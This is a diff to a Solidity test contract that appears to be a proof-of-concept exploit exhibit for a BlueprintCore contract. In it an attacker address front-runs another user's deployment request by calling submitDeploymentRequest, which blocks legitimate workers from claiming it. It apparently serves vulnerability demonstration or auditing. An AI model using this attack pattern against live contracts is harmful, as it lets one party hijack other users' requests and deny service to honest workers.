@@ -4,60 +4,52 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L01_r1 is ExhibitHarness {
-    address internal constant VICTIM = address(0xBEEF);
-    address internal constant LEGIT_WORKER = address(0xCAFE);
-    address internal constant ATTACKER = address(0xA77AC);
+    address internal constant USER = address(0xBEEF);
+    address internal constant WORKER_A = address(0x1001);
+    address internal constant WORKER_B = address(0x1002);
+    address internal constant ATTACKER = address(0xA77A);
+
+    bytes32 internal constant PROJECT_1 = keccak256("project-1");
+    bytes32 internal constant PROJECT_2 = keccak256("project-2");
+
+    function _createRequest(bytes32 pid, address user) private returns (bytes32) {
+        vm.prank(user);
+        return blueprint.createProjectIDAndDeploymentRequest(
+            pid,
+            "eyJ0eXBlIjoiREEifQ==",
+            "https://server.example"
+        );
+    }
+
+    function _claimData(bytes32 pid, bytes32 reqId) private pure returns (bytes memory) {
+        return abi.encodeWithSelector(
+            bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)")),
+            pid,
+            reqId
+        );
+    }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        // Baseline: a legitimate worker can claim a fresh deployment request.
-        bytes32 basePid = bytes32(uint256(0x1001));
-        bytes32 baseReq = _createDeploymentRequest(address(0x1234), basePid, "baseProposal");
+        bytes32 req1 = _createRequest(PROJECT_1, USER);
+        bytes32 req2 = _createRequest(PROJECT_2, USER);
 
-        vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe(
-            "claimDeploymentRequest",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (basePid, baseReq))
-        );
-        assertTrue(okBefore, "baseline legitimate claim failed");
+        // Legitimate worker successfully claims the first request.
+        vm.startPrank(WORKER_A);
+        bool okBefore = _probe("submitDeploymentRequest", address(blueprint), _claimData(PROJECT_1, req1));
+        vm.stopPrank();
+        assertTrue(okBefore, "legitimate claim before attack failed");
 
-        // Victim's request: attacker computes the deterministic requestID before creation.
-        bytes32 victimPid = bytes32(uint256(0x2002));
-        string memory victimProposal = "victimProposal";
-        bytes32 expectedReq = keccak256(
-            abi.encodePacked(block.timestamp, VICTIM, victimProposal, block.chainid, victimPid, uint256(0))
-        );
-
-        bytes32 victimReq = _createDeploymentRequest(VICTIM, victimPid, victimProposal);
-        assertEq(victimReq, expectedReq, "requestID mismatch");
-
-        // Attacker front-runs the legitimate worker and claims the victim's request.
+        // Attacker front-runs the second request and captures it.
         vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(victimPid, victimReq);
+        blueprint.submitDeploymentRequest(PROJECT_2, req2);
 
-        (BlueprintCore.Status status, address deployWorker) =
-            blueprint.requestDeploymentStatus(victimReq);
-        assertEq(uint256(status), uint256(BlueprintCore.Status.Pickup), "request not in Pickup");
-        assertEq(deployWorker, ATTACKER, "attacker is not deploy worker");
-
-        // Fresh legitimate operation of the same kind now reverts.
-        vm.prank(LEGIT_WORKER);
-        bool okAfter = _probe(
-            "claimDeploymentRequest",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (victimPid, victimReq))
-        );
-        assertFalse(okAfter, "legitimate worker claimed after attacker");
-    }
-
-    function _createDeploymentRequest(address user, bytes32 pid, string memory proposal)
-        private
-        returns (bytes32 requestID)
-    {
-        vm.prank(user);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, "https://example.com");
+        // A fresh legitimate worker can no longer claim the captured request.
+        vm.startPrank(WORKER_B);
+        bool okAfter = _probe("submitDeploymentRequest", address(blueprint), _claimData(PROJECT_2, req2));
+        vm.stopPrank();
+        assertFalse(okAfter, "legitimate claim after attack unexpectedly succeeded");
     }
 }
